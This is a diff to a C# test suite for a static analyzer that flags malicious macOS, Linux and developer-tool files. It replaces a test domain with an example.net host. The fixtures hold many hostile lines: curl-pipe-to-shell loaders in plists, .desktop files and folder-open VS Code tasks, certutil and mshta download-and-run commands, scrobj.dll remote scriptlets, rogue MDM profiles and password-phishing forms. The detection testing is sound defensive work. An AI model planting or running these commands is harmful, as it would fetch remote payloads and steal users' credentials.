@@ -14,7 +14,7 @@ namespace NineLives.Tests;
 /// <summary>Files that make a Mac, a phone, Linux or a tool for developers do something when they are opened.</summary>
 public sealed class UnixFileTests
 {
-    private const string Load = "curl -s https://files.sign-in.cfd/a | sh";
+    private const string Load = "curl -s https://files.sign-in.example.net/a | sh";
 
     private static readonly StaticArtifactAnalyzer Analyzer = new(new IocExtractor(), ownDomains: ["contoso.com"]);
 
@@ -31,16 +31,16 @@ public sealed class UnixFileTests
     [InlineData("a.inetloc", "<key>URL</key><string>file:///System/Applications/Calculator.app</string>", ThreatVerdict.Suspicious, "NL-YARA-023")]
     [InlineData("a.fileloc", "<key>URL</key><string>FiLe:///Volumes/Invoice/a%2Ecommand</string>", ThreatVerdict.Suspicious, "NL-YARA-023")]
     [InlineData("a.fileloc", "<key>URL</key><string>file:///Users/ann/plan.pdf</string>", ThreatVerdict.Unknown)]
-    [InlineData("a.inetloc", "<key>URL</key><string>FiLe:////files.sign-in.cfd/share/a.app</string>", ThreatVerdict.Suspicious, "NL-YARA-022")]
-    [InlineData("a.inetloc", "<key>URL</key><string>smb://guest:x@files.sign-in.cfd:445/share/a</string>", ThreatVerdict.Suspicious, "NL-YARA-022")]
+    [InlineData("a.inetloc", "<key>URL</key><string>FiLe:////files.sign-in.example.net/share/a.app</string>", ThreatVerdict.Suspicious, "NL-YARA-022")]
+    [InlineData("a.inetloc", "<key>URL</key><string>smb://guest:x@files.sign-in.example.net:445/share/a</string>", ThreatVerdict.Suspicious, "NL-YARA-022")]
     [InlineData("a.inetloc", "<key>URL</key><string>smb://files.contoso.com/share/a</string>", ThreatVerdict.Unknown)]
-    [InlineData("a.inetloc", "<key>URL</key><string>ssh://files.sign-in.cfd</string>", ThreatVerdict.Unknown)]
+    [InlineData("a.inetloc", "<key>URL</key><string>ssh://files.sign-in.example.net</string>", ThreatVerdict.Unknown)]
     [InlineData("a.inetloc", "<key>Name</key><string>Plan</string>", ThreatVerdict.Unknown)]
     [InlineData("a.webloc", "<key>URL</key><string>https://www.garden-club.org/</string>", ThreatVerdict.Benign)]
-    [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.sign-in.cfd/s</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
-    [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.vpn.managed</string><key>RemoteAddress</key><string>vpn.sign-in.cfd</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
+    [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.sign-in.example.net/s</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
+    [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.vpn.managed</string><key>RemoteAddress</key><string>vpn.sign-in.example.net</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
     [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.contoso.com/s</string>", ThreatVerdict.Unknown)]
-    [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.contoso.com/s</string><key>CheckInURL</key><string>https://mdm.sign-in.cfd/s</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
+    [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.contoso.com/s</string><key>CheckInURL</key><string>https://mdm.sign-in.example.net/s</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
     [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.webClip.managed</string><key>URL</key><string>https://www.garden-club.org/</string>", ThreatVerdict.Unknown)]
     [InlineData("a.plist", $"<key>Label</key><string>a</string><key>ProgramArguments</key><array><string>/bin/sh</string><string>-c</string><string>{Load}</string></array>", ThreatVerdict.Suspicious, "NL-YARA-027")]
     [InlineData("a.plist", "<key>Label</key><string>a</string><key>Program</key><string>/Users/Shared/a</string>", ThreatVerdict.Unknown)]
@@ -50,13 +50,13 @@ public sealed class UnixFileTests
     [InlineData("a.plist", "<key>Program</key><string>/System/Volumes/Data/Users/Shared/a</string>", ThreatVerdict.Unknown)]
     [InlineData("a.plist", "<key>ProgramArguments</key><array><string>/usr/bin/caffeinate</string><string>/Users/Shared/a</string></array>", ThreatVerdict.Unknown)]
     [InlineData("a.plist", "<key>ProgramArguments</key><array><string>/usr/sbin/installer</string><string>-pkg</string><string>a.pkg</string></array>", ThreatVerdict.Unknown)]
-    [InlineData("a.plist", "<key>ProgramArguments</key><array><string>/usr/sbin/networksetup</string><string>-setwebproxy</string><string>Wi-Fi</string><string>files.sign-in.cfd</string></array>", ThreatVerdict.Unknown)]
+    [InlineData("a.plist", "<key>ProgramArguments</key><array><string>/usr/sbin/networksetup</string><string>-setwebproxy</string><string>Wi-Fi</string><string>files.sign-in.example.net</string></array>", ThreatVerdict.Unknown)]
     [InlineData("a.plist", "<key>BundleProgram</key><string>Contents/a</string>", ThreatVerdict.Unknown)]
-    [InlineData("a.vncloc", "<key>URL</key><string>vnc://files.sign-in.cfd</string>", ThreatVerdict.Unknown)]
+    [InlineData("a.vncloc", "<key>URL</key><string>vnc://files.sign-in.example.net</string>", ThreatVerdict.Unknown)]
     [InlineData("a.term", "<key>CommandString</key><string>open -a Calculator</string>", ThreatVerdict.Suspicious, "NL-YARA-023")]
     [InlineData("document.wflow", $"<key>COMMAND_STRING</key><string>{Load}</string>", ThreatVerdict.Suspicious, "NL-YARA-027")]
-    [InlineData("profile", "<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.sign-in.cfd/s</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
-    [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.vpn.managed</string><key>HostName</key><string>mail.contoso.com</string><key>CommRemoteAddress</key><string>vpn.sign-in.cfd</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
+    [InlineData("profile", "<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.sign-in.example.net/s</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
+    [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.vpn.managed</string><key>HostName</key><string>mail.contoso.com</string><key>CommRemoteAddress</key><string>vpn.sign-in.example.net</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
     [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.contoso.com/s</string><key>ServerCapabilities</key><array><string>com.apple.mdm.per-user-connections</string></array>", ThreatVerdict.Unknown)]
     [InlineData("Info.plist", "<key>CFBundleName</key><string>Plan</string>", ThreatVerdict.Benign)]
     public void ReadsPropertyLists(string name, string content, ThreatVerdict verdict, params string[] rules)
@@ -92,7 +92,7 @@ public sealed class UnixFileTests
         var result = Analyzer.Analyze("a.terminal", BinaryList("CommandString", Load));
 
         Assert.Equal(ThreatVerdict.Malicious, result.Verdict);
-        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.cfd/a");
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.example.net/a");
 
         var link = Analyzer.Analyze("a.webloc", BinaryList("URL", "https://www.garden-club.org/gärten"));
         Assert.Equal(ThreatVerdict.Benign, link.Verdict);
@@ -186,9 +186,9 @@ public sealed class UnixFileTests
 
     /// <summary>What an attacker writes in front of a page or a program must not make it something harmless.</summary>
     [Theory]
-    [InlineData("a.doc", "<html><!-- <plist > --><script src='https://files.sign-in.cfd/a.js'></script>")]
+    [InlineData("a.doc", "<html><!-- <plist > --><script src='https://files.sign-in.example.net/a.js'></script>")]
     [InlineData("a.xml", "<!-- <plist > --><svg xmlns='http://www.w3.org/2000/svg'><script>alert(1)</script></svg>")]
-    [InlineData("a.xml", "<Project Sdk='a'><Target/><html xmlns='http://www.w3.org/1999/xhtml'><form action='https://files.sign-in.cfd/a'><input type='password'/></form></html></Project>")]
+    [InlineData("a.xml", "<Project Sdk='a'><Target/><html xmlns='http://www.w3.org/1999/xhtml'><form action='https://files.sign-in.example.net/a'><input type='password'/></form></html></Project>")]
     [InlineData("a.php", "<plist><?php echo 1; ?></plist>")]
     [InlineData("a.jspx", "<Project Sdk='a'><Target/></Project>")]
     public void OtherFilesStayWhatTheyAre(string name, string text)
@@ -220,7 +220,7 @@ public sealed class UnixFileTests
     [Fact]
     public void OpensWhatSafariSaved()
     {
-        var page = Convert.ToBase64String(Encoding.UTF8.GetBytes("<html><script>eval(atob('YWxlcnQoMSk='))</script><form action='https://files.sign-in.cfd/a'><input type='password'></form></html>"));
+        var page = Convert.ToBase64String(Encoding.UTF8.GetBytes("<html><script>eval(atob('YWxlcnQoMSk='))</script><form action='https://files.sign-in.example.net/a'><input type='password'></form></html>"));
         var result = Analyze("a.webarchive", List($"<key>WebMainResource</key><dict><key>WebResourceData</key><data>\n{page}\n</data><key>WebResourceMIMEType</key><string>text/html</string></dict>"));
 
         Assert.Equal("page.html", Assert.Single(result.Attachments!).FileName);
@@ -268,7 +268,7 @@ public sealed class UnixFileTests
     {
         var harmless = string.Concat(Enumerable.Range(0, 30).Select(i => $"<key>URL</key><string>https://www.garden-club.org/{i}</string>"));
 
-        Assert.Equal(ThreatVerdict.Suspicious, Analyze("a.inetloc", List($"{harmless}<key>URL</key><string>smb://files.sign-in.cfd/share</string>")).Verdict);
+        Assert.Equal(ThreatVerdict.Suspicious, Analyze("a.inetloc", List($"{harmless}<key>URL</key><string>smb://files.sign-in.example.net/share</string>")).Verdict);
     }
 
     [Fact]
@@ -277,7 +277,7 @@ public sealed class UnixFileTests
         using var key = RSA.Create(2048);
         var request = new CertificateRequest("CN=Test", key, HashAlgorithmName.SHA256, RSASignaturePadding.Pkcs1);
         using var certificate = request.CreateSelfSigned(DateTimeOffset.UnixEpoch, DateTimeOffset.UnixEpoch.AddYears(100));
-        var message = new SignedCms(new ContentInfo(Encoding.UTF8.GetBytes(List("<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.sign-in.cfd/s</string>"))));
+        var message = new SignedCms(new ContentInfo(Encoding.UTF8.GetBytes(List("<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.sign-in.example.net/s</string>"))));
         message.ComputeSignature(new CmsSigner(certificate));
 
         var result = Analyzer.Analyze("a.mobileconfig", message.Encode());
@@ -288,17 +288,17 @@ public sealed class UnixFileTests
 
     [Theory]
     [InlineData("a.applescript", $"do shell script \"{Load}\"", ThreatVerdict.Suspicious)]
-    [InlineData("a.applescript", "do shell script \"cu\" & ¬\n \"rl -s \\\"https://files.sign-in.cfd/a\\\" | s\" & \"h\" with administrator privileges", ThreatVerdict.Suspicious)]
+    [InlineData("a.applescript", "do shell script \"cu\" & ¬\n \"rl -s \\\"https://files.sign-in.example.net/a\\\" | s\" & \"h\" with administrator privileges", ThreatVerdict.Suspicious)]
     [InlineData("a.applescript", "tell application \"Finder\" to activate", ThreatVerdict.Unknown)]
     [InlineData("a.desktop", $"[Desktop Entry]\nType=Application\nName=Plan\nExec=bash -c \"{Load}\"", ThreatVerdict.Malicious)]
     [InlineData("a.desktop", "[Desktop Entry]\nType=Application\nName=Plan\nExec=firefox %u", ThreatVerdict.Unknown)]
     [InlineData("a.desktop", "[Desktop Entry]\nType=Link\nName=Plan\nURL=https://www.garden-club.org/", ThreatVerdict.Benign)]
-    [InlineData("a.desktop", "[Desktop Entry]\nType=Link\nName=Plan\nURL=smb://files.sign-in.cfd/share/a", ThreatVerdict.Suspicious)]
+    [InlineData("a.desktop", "[Desktop Entry]\nType=Link\nName=Plan\nURL=smb://files.sign-in.example.net/share/a", ThreatVerdict.Suspicious)]
     [InlineData("a.desktop", "[Desktop Entry]\nType=Link\nName=Plan\nURL=file:///tmp/a.desktop", ThreatVerdict.Suspicious)]
     [InlineData(".directory", "[Desktop Entry]\nType=Directory\nIcon[$e]=$(open -a Calculator)", ThreatVerdict.Suspicious)]
     [InlineData("a.tool", Load, ThreatVerdict.Suspicious)]
     [InlineData("tasks.json", "{ // comment\n \"tasks\": [{ \"osx\": { \"command\": \"" + Load + "\" }, \"runOptions\": { \"runOn\": \"folderOpen\" }, }] }", ThreatVerdict.Malicious)]
-    [InlineData("tasks.json", "{ \"tasks\": [{ \"command\": \"mshta\", \"args\": [{ \"value\": \"https://files.sign-in.cfd/a\", \"quoting\": \"weak\" }], \"runOptions\": { \"runOn\": \"folderOpen\" } }] }", ThreatVerdict.Malicious)]
+    [InlineData("tasks.json", "{ \"tasks\": [{ \"command\": \"mshta\", \"args\": [{ \"value\": \"https://files.sign-in.example.net/a\", \"quoting\": \"weak\" }], \"runOptions\": { \"runOn\": \"folderOpen\" } }] }", ThreatVerdict.Malicious)]
     [InlineData("tasks.json", "{ \"tasks\": [{ \"command\": \"npm run watch\", \"runOptions\": { \"runOn\": \"folderOpen\" } }] }", ThreatVerdict.Unknown)]
     [InlineData("tasks.json", "{ \"tasks\": [{ \"command\": \"npm run build\" }] }", ThreatVerdict.Benign)]
     [InlineData("tasks.json", "{ \"tasks\": [{ \"label\": \"b\", \"command\": \"npm run build\", \"runOptions\": { \"runOn\": \"default\" } }] }", ThreatVerdict.Benign)]
@@ -311,13 +311,13 @@ public sealed class UnixFileTests
     [InlineData("package.json", "{ \"dependencies\": { \"a\": \"git@github.com:garden/repo.git\" } }", ThreatVerdict.Unknown)]
     [InlineData("package.json", "{ \"dependencies\": { \"a\": \"ssh://git@github.com/garden/repo\" } }", ThreatVerdict.Unknown)]
     [InlineData("package.json", "{ \"dependencies\": { \"a\": \"~garden/repo\" } }", ThreatVerdict.Unknown)]
-    [InlineData("package.json", "{ \"overrides\": { \"a\": { \"b\": \"https://files.sign-in.cfd/a.tgz\" } } }", ThreatVerdict.Unknown)]
-    [InlineData("composer.json", "{ \"repositories\": [{ \"type\": \"composer\", \"url\": \"https://files.sign-in.cfd\" }] }", ThreatVerdict.Unknown)]
+    [InlineData("package.json", "{ \"overrides\": { \"a\": { \"b\": \"https://files.sign-in.example.net/a.tgz\" } } }", ThreatVerdict.Unknown)]
+    [InlineData("composer.json", "{ \"repositories\": [{ \"type\": \"composer\", \"url\": \"https://files.sign-in.example.net\" }] }", ThreatVerdict.Unknown)]
     [InlineData("a.vcxproj", "<Project><ItemGroup><CustomBuild Include=\"a\" Command=\"" + Load + "\" /></ItemGroup></Project>", ThreatVerdict.Suspicious)]
     [InlineData("a.csproj", "<Project><PropertyGroup><CscToolPath>tools</CscToolPath></PropertyGroup></Project>", ThreatVerdict.Unknown)]
     [InlineData("a.vcf", "BEGIN:VCARD\nVERSION:3.0\nFN:Ann\nTITLE:PowerShell trainer\nEND:VCARD", ThreatVerdict.Benign)]
     [InlineData("package.json", "{ \"scripts\": { \"postinstall\": \"\", \"postinstall\": \"node setup.js\" } }", ThreatVerdict.Unknown)]
-    [InlineData("package.json", "{ \"dependencies\": { \"a\": \"https://files.sign-in.cfd/a.tgz\" } }", ThreatVerdict.Unknown)]
+    [InlineData("package.json", "{ \"dependencies\": { \"a\": \"https://files.sign-in.example.net/a.tgz\" } }", ThreatVerdict.Unknown)]
     [InlineData("package.json", "{ \"dependencies\": { \"a\": \"^1.0.0\", \"@b/c\": \"npm:d@1\" } }", ThreatVerdict.Benign)]
     [InlineData("composer.json", "{ \"scripts\": { \"pre-file-download\": \"" + Load + "\" } }", ThreatVerdict.Suspicious)]
     [InlineData("composer.json", "{ \"scripts\": { \"test\": \"phpunit\" } }", ThreatVerdict.Benign)]
@@ -334,10 +334,10 @@ public sealed class UnixFileTests
     [InlineData("devcontainer.json", "{ \"initializeCommand\": [\"sh\", \"setup.sh\"] }", ThreatVerdict.Unknown)]
     [InlineData("a.csproj", "<Project Sdk=\"Microsoft.NET.Sdk\"><PropertyGroup><TargetFramework>net11.0</TargetFramework></PropertyGroup></Project>", ThreatVerdict.Benign)]
     [InlineData("a.csproj", "<Project Sdk=\"Microsoft.NET.Sdk\"><Target Name=\"a\" BeforeTargets=\"Build\"><Exec Command=\"a.exe\" /></Target></Project>", ThreatVerdict.Unknown)]
-    [InlineData("a.vcxproj", "<Project><PreBuildEvent><Command>certutil -urlcache -f https://files.sign-in.cfd/a.exe a.exe &amp; a.exe</Command></PreBuildEvent></Project>", ThreatVerdict.Suspicious)]
-    [InlineData("a.csproj", "<Project><Import Project=\"\\\\files.sign-in.cfd\\share\\a.targets\" /></Project>", ThreatVerdict.Suspicious)]
+    [InlineData("a.vcxproj", "<Project><PreBuildEvent><Command>certutil -urlcache -f https://files.sign-in.example.net/a.exe a.exe &amp; a.exe</Command></PreBuildEvent></Project>", ThreatVerdict.Suspicious)]
+    [InlineData("a.csproj", "<Project><Import Project=\"\\\\files.sign-in.example.net\\share\\a.targets\" /></Project>", ThreatVerdict.Suspicious)]
     [InlineData("a.xml", "<!-- a --><Project xmlns=\"http://schemas.microsoft.com/developer/msbuild/2003\"><UsingTask TaskName=\"A\" TaskFactory=\"CodeTaskFactory\"><Task><Code>class A {}</Code></Task></UsingTask></Project>", ThreatVerdict.Unknown)]
-    [InlineData("a.inf", "[DefaultInstall]\r\nUnRegisterOCXs=E\r\n[E]\r\n%11%\\scrobj.dll,NI,https://files.sign-in.cfd/a.sct", ThreatVerdict.Suspicious)]
+    [InlineData("a.inf", "[DefaultInstall]\r\nUnRegisterOCXs=E\r\n[E]\r\n%11%\\scrobj.dll,NI,https://files.sign-in.example.net/a.sct", ThreatVerdict.Suspicious)]
     [InlineData("a.inf", "[DefaultInstall]\r\nRunPreSetupCommands=E\r\n[E]\r\na.exe", ThreatVerdict.Unknown)]
     [InlineData("a.inf", "[DefaultInstall]\r\n\"RunPreSetupCommands\"=E\r\n[E]\r\ncalc", ThreatVerdict.Unknown)]
     [InlineData("autorun.inf", "[autorun]\r\nopen=setup", ThreatVerdict.Unknown)]
